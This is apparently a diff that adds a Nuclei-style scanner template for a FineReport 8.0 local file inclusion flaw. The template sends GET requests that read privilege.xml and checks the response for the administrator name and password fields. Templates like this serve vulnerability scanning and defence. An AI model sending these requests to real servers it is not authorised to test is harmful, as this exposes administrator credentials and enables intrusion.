@@ -1,0 +1,33 @@
+id: finereport-path-traversal
+name: FineReport 8.0 - Local File Inclusion
+author: pikpikcu
+severity: high
+description: FIneReport  8.0 is vulnerable to local file inclusion.
+tags:
+- finereport
+- lfi
+- vuln
+- nuclei
+references:
+- https://web.archive.org/web/20200506020241/http://foreversong.cn/archives/1378
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /WebReport/ReportServer?op=chart&cmd=get_geo_json&resourcepath=privilege.xml
+  - /report/ReportServer?op=chart&cmd=get_geo_json&resourcepath=privilege.xml
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <rootManagerName>
+    - <rootManagerPassword>
+  - type: status
+    status:
+    - 200
